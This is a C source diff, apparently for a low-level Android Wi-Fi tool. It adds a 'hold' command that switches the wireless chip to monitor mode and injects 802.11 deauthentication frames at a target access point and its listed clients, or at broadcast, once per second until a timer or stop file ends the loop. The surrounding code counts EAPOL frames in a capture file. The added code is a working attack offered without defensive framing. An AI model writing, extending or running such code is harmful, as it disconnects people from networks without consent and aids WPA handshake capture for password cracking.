@@ -380,6 +380,66 @@ static long do_inject(long s, const unsigned char *frame, int len, unsigned char
     return wl_call(s, ifr, &inj);
 }
 
+
+/* --- удержание: монитор + периодические деауты в одном процессе --- */
+static int file_exists(const char *p) {
+    long fd = sc4(56, -100, (long)p, 0, 0);
+    if (fd >= 0) { sc3(57, fd, 0, 0); return 1; }
+    return 0;
+}
+static void hold_run(long s, const char *bssidhex, const char *list, long secs, const char *stopfile) {
+    unsigned char bssid[6];
+    if (!mac_parse(bssidhex, bssid)) { puts_("bad bssid\n"); return; }
+    char ifr[64]; mk_ifr(ifr, "wlan0");
+    if_up(s, "wlan0", 1);
+    puts_("chanspec="); nums(set_chanspec(s, 0x100B)); puts_("\n");
+    int one = 1;
+    struct wl_ioctl on; on.cmd = 108; on.buf = &one; on.len = 4; on.set = 1; on.used = 0; on.needed = 0; on.driver = 0;
+    wl_call(s, ifr, &on);
+    int two = 2;
+    struct wl_ioctl nx; nx.cmd = 0x613; nx.buf = &two; nx.len = 4; nx.set = 1; nx.used = 0; nx.needed = 0; nx.driver = 0;
+    wl_call(s, ifr, &nx);
+    long ts[2]; ts[0] = 1; ts[1] = 0; sc3(101, 0, (long)ts, 0);
+    if_up(s, "radiotap0", 1);
+    unsigned int seq = 0; long sent = 0, ok = 0, rounds = 0;
+    long tbuf[2]; sc3(113, 1, (long)tbuf, 0); long start = tbuf[0];
+    while (1) {
+        sc3(113, 1, (long)tbuf, 0);
+        if (secs > 0 && tbuf[0] - start >= secs) break;
+        if (stopfile && stopfile[0] && file_exists(stopfile)) { puts_("stop-file\n"); break; }
+        const char *p2 = list;
+        int any = 0;
+        while (p2 && *p2) {
+            char piece[32]; int m = 0;
+            while (*p2 && *p2 != ',' && m < 31) piece[m++] = *p2++;
+            piece[m] = 0;
+            if (*p2 == ',') p2++;
+            while (*p2 == ' ') p2++;
+            unsigned char da[6];
+            if (piece[0] && mac_parse(piece, da)) {
+                unsigned char fr[26];
+                build_deauth(fr, da, bssid, seq++);
+                sent++; any = 1;
+                if (do_inject(s, fr, 26, 0) == 0) ok++;
+            }
+        }
+        if (!any) {
+            unsigned char da[6];
+            for (int i = 0; i < 6; i++) da[i] = 0xff;
+            unsigned char fr[26];
+            build_deauth(fr, da, bssid, seq++);
+            sent++;
+            if (do_inject(s, fr, 26, 0) == 0) ok++;
+        }
+        rounds++;
+        long sl[2]; sl[0] = 1; sl[1] = 0; sc3(101, (long)sl, 0, 0);  /* nanosleep 1s */
+    }
+    int zero = 0;
+    struct wl_ioctl off; off.cmd = 108; off.buf = &zero; off.len = 4; off.set = 1; off.used = 0; off.needed = 0; off.driver = 0;
+    wl_call(s, ifr, &off);
+    puts_("rounds="); nums(rounds); puts_(" sent="); nums(sent); puts_(" ok="); nums(ok); puts_("\n");
+}
+
 __attribute__((used)) void start_c(long *p) {
     long argc = p[0];
     char **argv = (char **)&p[1];
@@ -633,6 +693,14 @@ __attribute__((used)) void start_c(long *p) {
         const char *f = argc > 2 ? argv[2] : "/data/local/tmp/capauto.pcap";
         long n = count_eapol(f);
         puts_("eapol="); nums(n); puts_("\n");
+        sc3(93, 0, 0, 0);
+    }
+    if (eq_(argv[1], "hold")) {
+        const char *b = argc > 2 ? argv[2] : "";
+        const char *l = argc > 3 ? argv[3] : "";
+        long secs = argc > 4 ? atoi_(argv[4]) : 20;
+        const char *sf = argc > 5 ? argv[5] : "";
+        hold_run(s, b, l, secs, sf);
         sc3(93, 0, 0, 0);
     }
     if (eq_(argv[1], "clients")) {
